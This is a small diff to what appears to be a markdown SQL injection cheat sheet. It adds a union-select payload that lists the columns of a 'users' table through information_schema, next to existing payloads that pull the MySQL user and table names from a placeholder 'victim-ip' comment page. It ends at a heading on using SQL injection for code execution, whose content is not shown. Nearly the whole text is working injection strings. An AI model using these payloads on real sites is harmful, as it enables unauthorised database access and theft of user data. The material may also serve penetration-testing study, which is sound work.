@@ -28,5 +28,6 @@ Assume 5th column can be shown.
 * Get Mysql user: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,user(),6
 * Get all table names: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,table_name,6 FROM
 information_schema.tables
+* Get users: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,column_name,6 FROM information_schema.columns where table_name='users'
 
 ## 6. Use SQL Injection for code execution
